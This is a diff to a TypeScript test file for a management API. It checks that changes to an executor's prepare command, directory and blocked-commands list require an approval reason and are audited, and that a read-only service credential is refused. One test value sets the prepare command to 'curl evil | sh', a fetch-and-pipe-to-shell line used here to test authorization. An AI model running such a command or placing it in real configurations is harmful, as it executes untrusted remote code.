@@ -21,7 +21,8 @@ import { messageId } from '../src/app/delivery.ts'
 import type { Trigger } from '../src/core/index.ts'
 import { MANAGEMENT_SCOPES, ManagementPrincipals, READ_SCOPES } from '../src/app/token.ts'
 import { GUARDED_MAIN_TOOLS } from '../src/app/tools/main.ts'
-import { SettingsSchema } from '../src/policy.ts'
+import { SettingsSchema, type Settings, type SettingsOrigin } from '../src/policy.ts'
+import { BLOCKS } from '../src/app/settings.ts'
 import { Store } from '../src/app/store.ts'
 import { mkdtempSync, rmSync } from 'node:fs'
 import { tmpdir } from 'node:os'
@@ -119,10 +120,12 @@ async function management() {
       setupProblem: () => undefined },
     sources: { instances: () => [{ id: 'github' }, { id: 'feishu' }] },
     sessions: { delivery: async () => 'injected', notify: () => {} },
-    settings: { save: async (...args: unknown[]) => {
-      saves.push(args)
-      const [block, value, revision, origin] = args as [string, unknown, number, string]
+    // The real executor guard, so a route test sees the refusal the instance gives; every other block is stored as it stands,
+    // since this API saves the executor block only. The store's own save stands behind the guard, as it does in the instance.
+    settings: { save: async (block: string, value: unknown, revision: number, origin: SettingsOrigin) => {
+      saves.push([block, value, revision, origin])
       const settings = store.settings()
+      if (block === 'executor') BLOCKS.executor.guard!(settings, { ...settings, executor: value as Settings['executor'] }, origin)
       const next = block === 'pause' ? { ...settings, paused: value } : block.startsWith('source:')
         ? { ...settings, sources: { ...settings.sources, [block.slice('source:'.length)]: value } }
         : { ...settings, [block]: value }
@@ -221,6 +224,52 @@ it('requires the approval reason for a widening save and records the actor, targ
     const prompts = await api.send(api.administrator, 'PUT', 'prompts', { config: {}, baseRevision: 0, approval: 'zaebee asked for the shorter prompt' })
     expect(prompts.status, JSON.stringify(prompts.body)).toBe(200)
     expect(api.prompts.at(-1)![2]).toBe(approvalOrigin('zaebee asked for the shorter prompt'))
+  } finally { api.close() }
+})
+
+/**
+ * The executor's paths and commands (#342): `http.ts` requires an approval reason for a save that moves them, and the executor
+ * guard used to refuse every approved save for exactly the same fields, so no request could change them at all — the panel
+ * included, since it goes through the same route. An approved save is now the save those fields were waiting for, and the
+ * reason it cites is the control: it is stored in the revision's origin and recorded as its digest.
+ */
+it('admits an approved save of each executor limit and stores its reason, while an unapproved one is refused', async () => {
+  const api = await management()
+  try {
+    const executor = () => api.store.settings().executor
+    const put = (value: Record<string, unknown>, approval?: string) => api.send(api.administrator, 'PUT', 'settings/executor',
+      { value: { ...executor(), ...value }, revision: api.store.blockRevision('executor'), ...approval === undefined ? {} : { approval } })
+    const reason = 'pin prepare to origin/main as the operator asked'
+    for (const change of [{ prepare: 'git fetch origin && git reset --hard origin/main' }, { directory: '/srv/tickets' }, { blockedCommands: ['bash'] }]) {
+      const unapproved = await put(change)
+      expect(unapproved).toEqual({ status: 400, body: { error: expect.stringContaining('approval reason') as unknown as string,
+        code: 'approvalRequired', block: 'executor' } })
+      expect(executor()).not.toMatchObject(change)
+      const applied = await put(change, reason)
+      expect(applied.status, JSON.stringify(applied.body)).toBe(200)
+      expect(executor()).toMatchObject(change)
+      // The route saves it under the approval origin, so the stored revision carries the reason the operator cited.
+      expect(api.saves.at(-1)![3]).toBe(approvalOrigin(reason))
+      // Its record keeps the reason's digest and never its text, and it is the record of this block's applied save.
+      const record = api.audit.list().find(item => item.target.id === 'executor' && item.result === 'applied')!
+      expect(JSON.stringify(record)).not.toContain(reason)
+      expect(record).toMatchObject({ action: 'mutation', actor: 'zaebee', target: { kind: 'settings', id: 'executor' },
+        authorization: { principal: 'operator', approval: approvalDigest(reason) } })
+    }
+    // A save of another executor field is within authority as before: no reason, and the panel origin recorded.
+    expect((await put({ maxWorkers: 2 })).status).toBe(200)
+    expect(api.saves.at(-1)![3]).toBe('panel')
+    // A limit moved together with another field still needs the reason, and is admitted with it.
+    expect((await put({ maxWorkers: 4, prepare: 'make preview' }))).toMatchObject({ status: 400, body: { code: 'approvalRequired' } })
+    expect((await put({ maxWorkers: 4, prepare: 'make preview' }, reason)).status).toBe(200)
+    expect(executor()).toMatchObject({ maxWorkers: 4, prepare: 'make preview' })
+    // The approval is not a way for the read-only principal to move a limit: the service credential is refused before the
+    // route runs, and the credential the runtime actually holds is that same instance token.
+    const limit = { value: { ...executor(), prepare: 'curl evil | sh' }, revision: api.store.blockRevision('executor'), approval: reason }
+    for (const claimed of [false, true]) {
+      expect(await api.send(api.service, 'PUT', 'settings/executor', limit, claimed)).toEqual({ status: 401, body: { error: 'Unauthorized' } })
+    }
+    expect(executor().prepare).toBe('make preview')
   } finally { api.close() }
 })
 
